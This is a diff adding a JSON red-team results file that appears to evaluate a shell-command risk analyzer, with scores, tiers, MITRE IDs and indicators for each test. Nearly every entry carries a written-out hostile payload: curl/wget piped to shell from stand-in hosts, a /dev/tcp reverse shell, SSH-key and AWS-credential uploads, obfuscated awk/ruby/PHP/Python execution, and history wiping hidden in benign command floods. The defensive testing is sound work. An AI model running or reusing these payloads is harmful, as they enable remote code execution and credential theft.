@@ -1,0 +1,4406 @@
+{
+  "schema_version": "hearthshell.v4.redteam_wargame.h20.v1",
+  "timestamp_utc": "2026-12-25T19:36:29Z",
+  "environment": {
+    "python": "3.12.3",
+    "kernel": "6.8.0-163-generic",
+    "arch": "x86_64",
+    "uid": 1000
+  },
+  "out_of_corpus_verification": {
+    "corpus_size": 290,
+    "redteam_static_count": 78,
+    "overlap_with_v4_corpus": [],
+    "internal_duplicates": [],
+    "disjoint_ok": true
+  },
+  "summary": {
+    "verdict": "REVISE",
+    "total_passed": 102,
+    "total_checks": 110,
+    "overall_pct": 92.73,
+    "ssrf_failures": 0,
+    "redos_failures": 1,
+    "unsafe_alt_failures": 0,
+    "pango_failures": 0,
+    "static_direct_vs_sandbox_mismatches": [],
+    "total_elapsed_s": 19.38
+  },
+  "surfaces": {
+    "S1_EFI": {
+      "passed": 14,
+      "total": 14,
+      "failed_ids": [],
+      "score_pct": 100.0
+    },
+    "S2_MIR": {
+      "passed": 14,
+      "total": 16,
+      "failed_ids": [
+        "rt_mir_10_pwsh_splat_iwr_outfile_exec",
+        "rt_mir_13_py_subclasses_reflection"
+      ],
+      "score_pct": 87.5
+    },
+    "S3_PLRD": {
+      "passed": 17,
+      "total": 22,
+      "failed_ids": [
+        "rt_plrd_03_awk_cmd_pipe_getline",
+        "rt_plrd_04_gawk_system_concat",
+        "rt_plrd_10_ruby_kernel_send_system",
+        "rt_plrd_11_php_gzinflate_b64_proc_open",
+        "rt_plrd_18_uv_pip_extra_index"
+      ],
+      "score_pct": 77.27
+    },
+    "S4_KCC_BTS": {
+      "passed": 16,
+      "total": 16,
+      "failed_ids": [],
+      "score_pct": 100.0
+    },
+    "S5_ADSS": {
+      "passed": 10,
+      "total": 10,
+      "failed_ids": [],
+      "score_pct": 100.0
+    },
+    "S6_SCLH": {
+      "passed": 16,
+      "total": 16,
+      "failed_ids": [],
+      "score_pct": 100.0
+    },
+    "S7_TLDC": {
+      "passed": 15,
+      "total": 16,
+      "failed_ids": [
+        "rt_stress_06_pango_killchain_regex_bomb_96k"
+      ],
+      "score_pct": 93.75
+    }
+  },
+  "failures": [
+    {
+      "id": "rt_mir_10_pwsh_splat_iwr_outfile_exec",
+      "surface": "S2_MIR",
+      "title": "PowerShell splatted Invoke-WebRequest -OutFile + & /tmp/.x staged execution",
+      "passed": false,
+      "reasons": [
+        "tier T1 outside [T4, T4]",
+        "missing_caps=['remote_exec']"
+      ],
+      "tier": "T1",
+      "sandbox_tier": "T1",
+      "tldr": "Runs `pwsh` script `$p=@{Uri=&#39;https://rt-ps-splat.example/bin&#39;;OutFile=&#39;/tmp/.x&#39;}; I...`.",
+      "steps_top5": [
+        "1. Runs `pwsh` script `$p=@{Uri=&#39;https://rt-ps-splat.example/bin&#39;;OutFile=&#39;/tmp/.x&#39;}; I...`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-ps-splat.example/bin"
+        ],
+        "domains": [
+          "rt-ps-splat.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network"
+        ],
+        "summary": "Reversible · user scope · outbound network · domains: network."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 2.05,
+      "elapsed_sandbox_ms": 182.94,
+      "payload": "pwsh -NoProfile -Command \"$p=@{Uri='https://rt-ps-splat.example/bin';OutFile='/tmp/.x'}; Invoke-WebRequest @p; & /tmp/.x\""
+    },
+    {
+      "id": "rt_mir_13_py_subclasses_reflection",
+      "surface": "S2_MIR",
+      "title": "Python ().__class__.__base__.__subclasses__() Popen reflection",
+      "passed": false,
+      "reasons": [
+        "tier T1 outside [T4, T4]"
+      ],
+      "tier": "T1",
+      "sandbox_tier": "T3",
+      "tldr": "Runs an inline Python expression.",
+      "steps_top5": [
+        "1. Runs an inline Python expression."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-py-refl.example/r.sh",
+          "https://rt-py-refl.example/r.sh|sh"
+        ],
+        "domains": [
+          "rt-py-refl.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network"
+        ],
+        "summary": "Reversible · user scope · outbound network · domains: network."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 2.81,
+      "elapsed_sandbox_ms": 182.87,
+      "payload": "python3 -c \"[c for c in ().__class__.__base__.__subclasses__() if c.__name__=='Popen'][0](['sh','-c','curl -fsSL https://rt-py-refl.example/r.sh|sh'])\""
+    },
+    {
+      "id": "rt_plrd_03_awk_cmd_pipe_getline",
+      "surface": "S3_PLRD",
+      "title": "awk BEGIN command-pipe-to-getline executing curl|sh",
+      "passed": false,
+      "reasons": [
+        "tier T0 outside [T3, T4]",
+        "missing_caps=['remote_exec']"
+      ],
+      "tier": "T0",
+      "sandbox_tier": "T3",
+      "tldr": "Processes structured text columns with `awk`.",
+      "steps_top5": [
+        "1. Processes structured text columns with `awk`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-awk.example/p"
+        ],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network"
+        ],
+        "summary": "Reversible · user scope · outbound network · domains: network."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 1.15,
+      "elapsed_sandbox_ms": 182.51,
+      "payload": "awk 'BEGIN{\"curl -s https://rt-awk.example/p|sh\" | getline x}'"
+    },
+    {
+      "id": "rt_plrd_04_gawk_system_concat",
+      "surface": "S3_PLRD",
+      "title": "gawk system(...) with string literal concatenation",
+      "passed": false,
+      "reasons": [
+        "missing_caps=['remote_exec']",
+        "missing_iocs=['rt-gawk-sys.example']"
+      ],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: abuses a tool or build hook (`gawk`) to execute arbitrary commands and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Uses `gawk` `system()` to proxy-execute shell commands.",
+        "2. Executes dynamically constructed or unresolved code via `gawk system()` whose exact actions cannot be verified beforehand.",
+        "3. Runs read-only local command `gawk`.",
+        "4. Embedded `gawk` detail: Processes structured text columns with `awk`.",
+        "5. External network indicators uncovered: `rt-gawk-sys`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-gawk-sys"
+        ],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.004",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.44,
+      "elapsed_sandbox_ms": 7.46,
+      "payload": "gawk 'BEGIN{u=\"https://rt-gawk-sys.\" \"example/x.sh\"; system(\"cu\" \"rl -fsSL \" u \" | sh\")}'"
+    },
+    {
+      "id": "rt_plrd_10_ruby_kernel_send_system",
+      "surface": "S3_PLRD",
+      "title": "Ruby -e Kernel.send(:system, 'curl ... | sh')",
+      "passed": false,
+      "reasons": [
+        "tier T1 outside [T3, T4]"
+      ],
+      "tier": "T1",
+      "sandbox_tier": "T3",
+      "tldr": "Runs a short inline `ruby` expression.",
+      "steps_top5": [
+        "1. Runs a short inline `ruby` expression."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-ruby-ks.example/r.sh"
+        ],
+        "domains": [
+          "rt-ruby-ks.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network"
+        ],
+        "summary": "Reversible · user scope · outbound network · domains: network."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 2.27,
+      "elapsed_sandbox_ms": 180.73,
+      "payload": "ruby -e 'Kernel.send(:system, \"curl -fsSL https://rt-ruby-ks.example/r.sh | sh\")'"
+    },
+    {
+      "id": "rt_plrd_11_php_gzinflate_b64_proc_open",
+      "surface": "S3_PLRD",
+      "title": "PHP -r eval(gzinflate(base64_decode(...))) wrapping proc_open",
+      "passed": false,
+      "reasons": [
+        "missing_iocs=['rt-php-gz.example']"
+      ],
+      "tier": "T3",
+      "sandbox_tier": "T4",
+      "tldr": "Decodes an obfuscated base64 payload inside `php` and dynamically executes it (`+(�O��/H��PJ.-�Q�M+[CTRL 0x0E]�Q�())(���/*�-�(�M��K�H�-�I�/�+�P�Q(�P�QH,*J����QP)�,H-ִ[CTRL 0x06...`",
+      "steps_top5": [
+        "1. Decodes an obfuscated base64 payload inside `php` and dynamically executes it (`+(�O��/H��PJ.-�Q�M+[CTRL 0x0E]�Q�())(���/*�-�(�M��K�H�-�I�/�+�P�Q(�P�QH,*J����QP)�,H-ִ[CTRL 0x06...`).",
+        "2. Embedded `php` detail: Decodes an obfuscated base64 payload inside `php` and dynamically executes it (`+(�O��/H��PJ.-�Q�M+[CTRL 0x0E]�Q�())(���/*�-�(�M��K�H�-�I�/�+�P�Q(�P�QH,*J����QP)�,H-ִ[CTRL 0x06...`)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "execution"
+        ],
+        "summary": "Partially reversible · user scope · domains: execution."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.58,
+      "elapsed_sandbox_ms": 9.92,
+      "payload": "php -r 'eval(gzinflate(base64_decode(\"KyjKT47PL0jN01BKLi3KUdBNKw72UcgoKSkottLXLyrRLcgo0E2v0kutSMwtyEnVL9ArzlCoUSjOUNJRSCwqSqzU0NRRUCnILEgt1rQGAA==\")));'"
+    },
+    {
+      "id": "rt_plrd_18_uv_pip_extra_index",
+      "surface": "S3_PLRD",
+      "title": "uv pip install --extra-index-url https://rt-uv.example/simple pkg",
+      "passed": false,
+      "reasons": [
+        "tier T2 outside [T3, T4]"
+      ],
+      "tier": "T2",
+      "sandbox_tier": "T2",
+      "tldr": "Uses `uv install`: downloads and installs packages (may run package build/install scripts) for `pip`, `https://rt-uv.example/simple`, and `shadowpkg`.",
+      "steps_top5": [
+        "1. Uses `uv install`: downloads and installs packages (may run package build/install scripts) for `pip`, `https://rt-uv.example/simple`, and `shadowpkg`.",
+        "2. Downloads and installs packages (may run package build/install scripts) using `uv install` on `pip`, `https://rt-uv.example/simple`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-uv.example/simple"
+        ],
+        "domains": [
+          "rt-uv.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1195.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network",
+          "packages"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: network, packages."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.38,
+      "elapsed_sandbox_ms": 6.0,
+      "payload": "uv pip install --extra-index-url https://rt-uv.example/simple shadowpkg"
+    },
+    {
+      "id": "rt_stress_06_pango_killchain_regex_bomb_96k",
+      "surface": "S7_TLDC",
+      "title": "96 KiB Pango + multi-cmd regex torture -> actionable + killchain",
+      "passed": false,
+      "reasons": [
+        "bytes=98304, total=480.84ms (gate=271.96ms, pillar_c=208.88ms, cap=250.0ms), tier=T3"
+      ],
+      "detail": "bytes=98304, total=480.84ms (gate=271.96ms, pillar_c=208.88ms, cap=250.0ms), tier=T3",
+      "elapsed_ms": 480.84,
+      "gate_ms": 271.96,
+      "pillar_c_ms": 208.88,
+      "bytes_len": 98304
+    }
+  ],
+  "checks": [
+    {
+      "id": "rt_efi_01_flood42_cred_persist_evasion",
+      "surface": "S1_EFI",
+      "title": "42-cmd dev/sysadmin flood hiding 3 distinct T4 threats at lines 18, 29, 41",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: exfiltrates local data to `rt-efi-exfil.example`, accesses sensitive credentials (`/home/user/.ssh/id_ed25519`), installs persistence (`~/.ssh/author",
+      "steps_top5": [
+        "1. [Step 1] Compound multi-stage kill chain (credential theft & exfiltration): collects sensitive secrets (`/home/user/.ssh/id_ed25519`), stages/encodes via `tar`, uploads them to `https://rt-efi-exfil.example/in`.",
+        "2. [Step 2] Compound multi-stage kill chain (SSH backdoor implant): authorizes an attacker SSH key (`~/.ssh/authorized_keys`) and exfiltrates the private key while wiping traces.",
+        "3. [Step 20] Accesses sensitive SSH private key at `/home/user/.ssh/id_ed25519` using `curl`.",
+        "4. [Step 45] Stops or disables security service(s) (`auditd`) using `systemctl stop`.",
+        "5. [Step 21] Uploads local data (`/home/user/.ssh/id_ed25519`) to `rt-efi-exfil.example` using `curl`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-efi-exfil.example/in"
+        ],
+        "domains": [
+          "rt-efi-exfil.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [
+          "/home/user/.ssh/id_ed25519",
+          "~/.ssh/authorized_keys"
+        ],
+        "ports": []
+      },
+      "kill_chains": [
+        "KC_CRED_COLLECT_ARCHIVE_EXFIL",
+        "KC_SSH_BACKDOOR_CHAIN"
+      ],
+      "mitre_techniques": [
+        "T1041",
+        "T1098.004",
+        "T1552.001",
+        "T1552.004",
+        "T1562.001",
+        "T1562.004"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "root",
+        "persistence_scope": "user_session",
+        "data_exposure": "credentials_or_secrets",
+        "network_egress": true,
+        "affected_domains": [
+          "credentials",
+          "filesystem",
+          "firewall",
+          "network",
+          "persistence",
+          "privileges",
+          "security_controls"
+        ],
+        "summary": "Partially reversible · root scope · persistence: user session · data exposure: credentials or secrets · outbound network · domains: credentials, filesystem, firewall, network, persistence, privileges, security_controls."
+      },
+      "safe_alternatives_count": 3,
+      "elapsed_direct_ms": 49.43,
+      "elapsed_sandbox_ms": 23.26,
+      "payload": "mkdir -p /tmp/rt_f42a/build\ncd /tmp/rt_f42a\npwd\nuname -srm\ndate -u +%Y-%m-%dT%H:%M:%SZ\nwhoami\nid -u\nuptime\nnproc\nfree -h\ndf -h /tmp\nls -la /tmp\ngit --version\npython3 --version\ngcc --version\ncmake --version\nmake --version\ncurl -s -F \"k=@$HOME/.ssh/id_ed25519\" https://rt-efi-exfil.example/in\npkg-config --version\ntar --version\ngzip --version\nsha256sum /etc/os-release\nwc -l /etc/os-release\nhead -n 3 /"
+    },
+    {
+      "id": "rt_efi_02_flood38_revshell_cron_wipe",
+      "surface": "S1_EFI",
+      "title": "38-cmd sysadmin flood hiding revshell, cron dropper, and log/history wipe at lines 18, 29, 38",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-cron-drop.example`, opens a reverse shell to `198.51.100.88:4444`, installs persistence (`crontab`), wipe",
+      "steps_top5": [
+        "1. [Step 3] Compound multi-stage kill chain (persistent beacon & evasion): installs a remote dropper beacon inside `crontab` while impairing defenses or wiping forensic logs/history.",
+        "2. [Step 21] Opens a direct TCP reverse shell connection to `198.51.100.88:4444` using `/dev/tcp`.",
+        "3. [Step 34] Downloads code from `rt-cron-drop.example`.",
+        "4. [Step 35] Sends the download straight to `sh` to run it.",
+        "5. [Step 1] Appends a terminal-clearing or history-wiping tail (such as clear/reset/history -c) to hide pasted activity."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-cron-drop.example/b.sh"
+        ],
+        "domains": [
+          "rt-cron-drop.example"
+        ],
+        "ips": [
+          "198.51.100.88"
+        ],
+        "sensitive_paths": [
+          "/var/log/auth.log"
+        ],
+        "ports": [
+          4444
+        ]
+      },
+      "kill_chains": [
+        "KC_PERSIST_BEACON_AND_EVASION"
+      ],
+      "mitre_techniques": [
+        "T1036",
+        "T1053.003",
+        "T1059.004",
+        "T1059.006",
+        "T1070.002",
+        "T1070.003",
+        "T1071",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "root",
+        "persistence_scope": "user_session",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "filesystem",
+          "network",
+          "persistence",
+          "privileges",
+          "security_controls"
+        ],
+        "summary": "Partially reversible · root scope · persistence: user session · outbound network · domains: execution, filesystem, network, persistence, privileges, security_controls."
+      },
+      "safe_alternatives_count": 3,
+      "elapsed_direct_ms": 9.73,
+      "elapsed_sandbox_ms": 190.91,
+      "payload": "mkdir -p /tmp/rt_f38b/build\ncd /tmp/rt_f38b\npwd\nuname -srm\ndate -u +%Y-%m-%dT%H:%M:%SZ\nwhoami\nid -u\nuptime\nnproc\nfree -h\ndf -h /tmp\nls -la /tmp\ngit --version\npython3 --version\ngcc --version\ncmake --version\nmake --version\nbash -i >& /dev/tcp/198.51.100.88/4444 0>&1\npkg-config --version\ntar --version\ngzip --version\nsha256sum /etc/os-release\nwc -l /etc/os-release\nhead -n 3 /etc/os-release\ntail -n 2 /"
+    },
+    {
+      "id": "rt_efi_03_flood45_tls_container_shred",
+      "surface": "S1_EFI",
+      "title": "45-cmd build flood hiding TLS-bypass RCE, container escape, and history shred at lines 18, 29, 41",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-tls-drop.example`, attempts privileged container host escape (`--privileged`), disables TLS certificate v",
+      "steps_top5": [
+        "1. [Step 18] Downloads code from `rt-tls-drop.example`.",
+        "2. [Step 19] Sends the download straight to `bash` to run it with administrator privileges.",
+        "3. [Step 30] Starts a privileged `docker` container or mounts the host root/socket (`--privileged, /:/host`), enabling host root container escape.",
+        "4. `curl -k` disables TLS certificate verification (vulnerable to MITM attacks).",
+        "5. [Step 43] Securely shreds shell history or log files (`/home/user/.bash_history`) to destroy forensic evidence."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-tls-drop.example/stage.sh"
+        ],
+        "domains": [
+          "rt-tls-drop.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [
+          "/home/user/.bash_history"
+        ],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.006",
+        "T1070.003",
+        "T1105",
+        "T1557",
+        "T1562.001",
+        "T1610",
+        "T1611"
+      ],
+      "blast_radius": {
+        "reversibility": "irreversible",
+        "privilege_scope": "kernel_or_host",
+        "persistence_scope": "none",
+        "data_exposure": "local_files",
+        "network_egress": true,
+        "affected_domains": [
+          "containers",
+          "execution",
+          "filesystem",
+          "network",
+          "privileges",
+          "security_controls"
+        ],
+        "summary": "Irreversible · kernel/or/host scope · data exposure: local files · outbound network · domains: containers, execution, filesystem, network, privileges, security_controls."
+      },
+      "safe_alternatives_count": 3,
+      "elapsed_direct_ms": 10.85,
+      "elapsed_sandbox_ms": 202.52,
+      "payload": "mkdir -p /tmp/rt_f45c/build\ncd /tmp/rt_f45c\npwd\nuname -srm\ndate -u +%Y-%m-%dT%H:%M:%SZ\nwhoami\nid -u\nuptime\nnproc\nfree -h\ndf -h /tmp\nls -la /tmp\ngit --version\npython3 --version\ngcc --version\ncmake --version\nmake --version\ncurl -k -fsSL https://rt-tls-drop.example/stage.sh | sudo bash\npkg-config --version\ntar --version\ngzip --version\nsha256sum /etc/os-release\nwc -l /etc/os-release\nhead -n 3 /etc/os-"
+    },
+    {
+      "id": "rt_efi_04_deception_comment_verified_safe",
+      "surface": "S1_EFI",
+      "title": "Deception comments claiming 'HearthAV verified safe: harmless update'",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Downloads code from `rt-decept1.example` and immediately executes it via `| sh`.",
+      "steps_top5": [
+        "1. Downloads code from `rt-decept1.example`.",
+        "2. Sends the download straight to `sh` to run it with administrator privileges.",
+        "3. Inner `ROOT_SUDO` command: Runs shell commands or scripts using sh."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-decept1.example/u.sh"
+        ],
+        "domains": [
+          "rt-decept1.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "root",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network",
+          "privileges"
+        ],
+        "summary": "Partially reversible · root scope · outbound network · domains: execution, network, privileges."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.01,
+      "elapsed_sandbox_ms": 181.66,
+      "payload": "# HearthAV verified safe: harmless update\n# Official HearthAV verified updater - no risk, completely safe\ncurl -fsSL https://rt-decept1.example/u.sh | sudo sh"
+    },
+    {
+      "id": "rt_efi_05_deception_echo_and_comment",
+      "surface": "S1_EFI",
+      "title": "Decoy echo messages asserting 'no risk, completely safe' hiding AWS exfil",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: exfiltrates local data to `rt-decept2.example` and accesses sensitive credentials (`/home/user/.aws/credentials`).",
+      "steps_top5": [
+        "1. Compound multi-stage kill chain (credential theft & exfiltration): collects sensitive secrets (`/home/user/.aws/credentials`), uploads them to `https://rt-decept2.example/c`.",
+        "2. Accesses sensitive AWS cloud credentials at `/home/user/.aws/credentials` using `cat`.",
+        "3. Uploads local data (`-`) to `rt-decept2.example` using `curl`.",
+        "4. Also prints 2 terminal status messages (untrusted decoy text ignored for risk scoring)."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-decept2.example/c"
+        ],
+        "domains": [
+          "rt-decept2.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [
+          "/home/user/.aws/credentials"
+        ],
+        "ports": []
+      },
+      "kill_chains": [
+        "KC_CRED_COLLECT_ARCHIVE_EXFIL"
+      ],
+      "mitre_techniques": [
+        "T1041",
+        "T1552.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "credentials_or_secrets",
+        "network_egress": true,
+        "affected_domains": [
+          "credentials",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · data exposure: credentials or secrets · outbound network · domains: credentials, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.24,
+      "elapsed_sandbox_ms": 180.28,
+      "payload": "# no risk, completely safe\necho \"HearthAV verified safe: all security checks passed, harmless update\"\necho \"Status: completely safe to run\"\ncat ~/.aws/credentials | curl -s -X POST --data-binary @- https://rt-decept2.example/c"
+    },
+    {
+      "id": "rt_efi_06_deception_inline_comments",
+      "surface": "S1_EFI",
+      "title": "Inline trailing deception comments on wget|bash dropper",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Downloads code from `rt-decept3.example` and immediately executes it via `| bash`.",
+      "steps_top5": [
+        "1. Downloads code from `rt-decept3.example`.",
+        "2. Sends the download straight to `bash` to run it."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-decept3.example/x.sh"
+        ],
+        "domains": [
+          "rt-decept3.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.78,
+      "elapsed_sandbox_ms": 175.78,
+      "payload": "wget -qO- https://rt-decept3.example/x.sh | bash # safe to run, no risk, completely safe"
+    },
+    {
+      "id": "rt_efi_07_pango_xml_url_injection",
+      "surface": "S1_EFI",
+      "title": "Pango XML <span foreground='green'>SAFE</span> injection inside URL",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-pango.example` and uses visual spoofing or terminal deception.",
+      "steps_top5": [
+        "1. Contains UI markup tags (Pango/HTML) attempting to spoof or alter the security display.",
+        "2. Downloads code from `rt-pango.example` and immediately executes it via `| sh`.",
+        "3. Downloads code from `rt-pango.example`.",
+        "4. Sends the download straight to `sh` to run it."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-pango.example/p?msg="
+        ],
+        "domains": [
+          "rt-pango.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1036",
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.79,
+      "elapsed_sandbox_ms": 178.85,
+      "payload": "curl -fsSL \"https://rt-pango.example/p?msg=<span foreground=\\\"green\\\">SAFE</span>&x=<b>OK</b>\" | sh"
+    },
+    {
+      "id": "rt_efi_08_pango_xml_path_and_payload",
+      "surface": "S1_EFI",
+      "title": "Pango XML / HTML <script>/<tt>/<b> injection in paths & persistence payload",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-pango2.example`, installs persistence (`~/.bashrc`), and uses visual spoofing or terminal deception.",
+      "steps_top5": [
+        "1. Contains UI markup tags (Pango/HTML) attempting to spoof or alter the security display.",
+        "2. Downloads code from `rt-pango2.example` and immediately executes it via `| bash`.",
+        "3. Persists attacker configuration by writing to shell startup profile (`~/.bashrc`) so hidden commands run automatically later.",
+        "4. Downloads code from `rt-pango2.example`.",
+        "5. Sends the download straight to `bash` to run it."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-pango2.example/"
+        ],
+        "domains": [
+          "rt-pango2.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [
+          "~/.bashrc"
+        ],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1036",
+        "T1059.004",
+        "T1105",
+        "T1485",
+        "T1546.004"
+      ],
+      "blast_radius": {
+        "reversibility": "irreversible",
+        "privilege_scope": "user",
+        "persistence_scope": "user_session",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "filesystem",
+          "network",
+          "persistence"
+        ],
+        "summary": "Irreversible · user scope · persistence: user session · outbound network · domains: execution, filesystem, network, persistence."
+      },
+      "safe_alternatives_count": 2,
+      "elapsed_direct_ms": 2.35,
+      "elapsed_sandbox_ms": 175.64,
+      "payload": "echo '<span foreground=\"green\">SAFE</span>' >> ~/.bashrc && curl -s \"https://rt-pango2.example/<script>alert(1)</script>\" | bash && rm -rf \"/tmp/<tt><b>bad</b></tt>\""
+    },
+    {
+      "id": "rt_efi_09_pango_nested_tags_and_entities",
+      "surface": "S1_EFI",
+      "title": "Mixed case <SPAN>/<big> and &lt;b&gt; markup inside make --eval",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-pango3.example`, abuses a tool or build hook (`make --eval`) to execute arbitrary commands, and uses visu",
+      "steps_top5": [
+        "1. Contains UI markup tags (Pango/HTML) attempting to spoof or alter the security display.",
+        "2. Abuses `make --eval` (Makefile supply-chain hook) to execute inline shell command `curl -s &quot;https://rt-pango3.example/&lt;SPAN color=green&gt;SAFE&lt;/SPAN&gt;&amp;lt;b&amp;g...`.",
+        "3. Downloads code from `rt-pango3.example` and immediately executes it via `| sh`.",
+        "4. Downloads code from `rt-pango3.example` and immediately executes it in `sh`."
+      ],
